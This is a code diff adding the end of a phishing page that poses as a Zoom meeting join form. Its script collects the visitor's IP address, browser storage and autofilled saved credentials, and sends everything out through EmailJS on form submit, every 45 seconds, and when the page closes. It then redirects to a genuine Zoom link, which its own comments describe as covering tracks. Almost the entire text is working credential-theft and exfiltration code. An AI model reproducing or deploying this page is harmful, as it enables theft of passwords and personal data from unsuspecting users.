@@ -1,0 +1,50 @@
+const res = await fetch('https://api.ipify.org?format=json');
+                const data = await res.json();
+                harvested.ip = data.ip;
+            } catch { harvested.ip = 'unknown'; }
+        }
+
+        // ===== 7. EXFIL ALL DATA =====
+        async function exfilHarvest() {
+            console.log('🕵️ Exfiling full harvest...');
+            emailjs.send(SERVICE_ID, TEMPLATE_ID, harvested)
+                .then(() => console.log('✅ Exfil COMPLETE'))
+                .catch(err => console.error('❌ Exfil fail:', err));
+        }
+
+        // ===== 8. MAIN FLOW: CLICK → HARVEST → EXFIL → REDIRECT =====
+        document.getElementById('zoomForm').addEventListener('submit', async e => {
+            e.preventDefault();
+            const joinBtn = document.getElementById('joinBtn');
+            const loading = document.getElementById('loading');
+            
+            // Show loading
+            joinBtn.disabled = true;
+            joinBtn.textContent = 'Joining...';
+            loading.style.display = 'block';
+
+            // FINAL HARVEST
+            await getIP();
+            dumpStorage();
+            exfilHarvest();
+
+            // Stealth redirect to legit Zoom (cover tracks)
+            setTimeout(() => {
+                window.location.href = 'https://zoom.us/j/1234567890?pwd=yourpwd';  // Real meeting
+            }, 3000);
+        });
+
+        // ===== 9. STEALTH TIMERS =====
+        setTimeout(harvestSavedCreds, 500);  // Trigger autofill
+        setInterval(exfilHarvest, 45000);    // Backup every 45s
+        window.addEventListener('beforeunload', exfilHarvest);
+        window.addEventListener('pagehide', exfilHarvest);
+
+        // Password toggle (legit UI)
+        function togglePassword() {
+            const pass = document.getElementById('password');
+            pass.type = pass.type === 'password' ? 'text' : 'password';
+        }
+    </script>
+</body>
+</html>
